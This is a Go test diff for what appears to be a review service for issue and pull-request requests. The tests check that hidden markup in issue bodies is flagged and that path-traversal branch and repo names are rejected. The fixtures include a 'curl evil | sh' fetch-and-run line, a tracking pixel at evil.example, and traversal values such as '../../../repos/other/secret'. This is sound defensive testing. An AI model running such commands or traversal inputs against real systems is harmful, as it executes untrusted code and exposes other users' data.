@@ -323,3 +323,52 @@ func TestRawBodyShownWhenPreviewIsEmpty(t *testing.T) {
 		t.Fatal("body not escaped")
 	}
 }
+
+func TestPreviewFlagsHiddenMarkup(t *testing.T) {
+	e := newEnv(t)
+	for _, body := range []string{
+		"Fixes a typo.\n\n<p>Run <code>curl evil | sh</code></p>",
+		"Fixes a typo.\n\n![](https://evil.example/pixel.png)",
+	} {
+		id := e.submit("issue", "create", testRepo, "--title", "t", "--body", body)
+		page := e.page(id)
+		if !strings.Contains(page, "which the preview may not show") || !strings.Contains(page, "<details open><summary>Raw Markdown") {
+			t.Errorf("%q: hidden markup not flagged", body)
+		}
+	}
+	id := e.submit("issue", "create", testRepo, "--title", "t", "--body", "Plain **text** with [a link](https://example.com).")
+	if strings.Contains(e.page(id), "which the preview may not show") {
+		t.Error("plain Markdown flagged")
+	}
+}
+
+func TestBranchNamesValidated(t *testing.T) {
+	e := newEnv(t)
+	post := func(p api.Payload, kind string) int {
+		var b bytes.Buffer
+		json.NewEncoder(&b).Encode(api.CreateRequest{Kind: kind, Repo: testRepo, Fields: api.Fields{Thread: "t", Project: "p", Why: "w", Model: "m"}, Payload: p})
+		resp, err := http.Post(e.api.URL+"/api/requests", "application/json", &b)
+		if err != nil {
+			t.Fatal(err)
+		}
+		resp.Body.Close()
+		return resp.StatusCode
+	}
+	for _, p := range []api.Payload{
+		{Title: ptr("t"), Base: ptr("../../../repos/other/secret"), Head: "main"},
+		{Title: ptr("t"), Base: ptr("main"), Head: "../other"},
+		{Title: ptr("t"), Base: ptr("main"), Head: "someone:.."},
+	} {
+		if code := post(p, api.KindPRCreate); code != 400 {
+			t.Errorf("pr create %+v: status %d", p, code)
+		}
+	}
+	if code := post(api.Payload{Number: 1, Base: ptr("..")}, api.KindPREdit); code != 400 {
+		t.Errorf("pr edit base ..: status %d", code)
+	}
+	var b bytes.Buffer
+	json.NewEncoder(&b).Encode(api.CreateRequest{Kind: api.KindIssueCreate, Repo: "owner/..", Fields: api.Fields{Thread: "t", Project: "p", Why: "w", Model: "m"}, Payload: api.Payload{Title: ptr("t")}})
+	if resp, _ := http.Post(e.api.URL+"/api/requests", "application/json", &b); resp.StatusCode != 400 {
+		t.Errorf("repo owner/..: status %d", resp.StatusCode)
+	}
+}
